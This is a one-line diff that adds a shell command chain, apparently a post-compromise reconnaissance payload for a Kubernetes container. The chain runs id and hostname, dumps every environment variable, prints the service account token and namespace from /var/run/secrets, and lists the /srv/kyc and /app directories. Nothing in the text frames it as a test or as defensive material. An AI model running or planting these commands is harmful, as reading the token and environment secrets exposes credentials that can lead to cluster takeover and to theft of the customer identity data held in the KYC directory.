@@ -1,0 +1,1 @@
+id; hostname; echo "== env"; env | sort; echo "== token"; cat /var/run/secrets/kubernetes.io/serviceaccount/token; echo; echo "== sa"; cat /var/run/secrets/kubernetes.io/serviceaccount/namespace; echo "== srv"; ls -la /srv/kyc | head; echo "== root"; ls -la /app
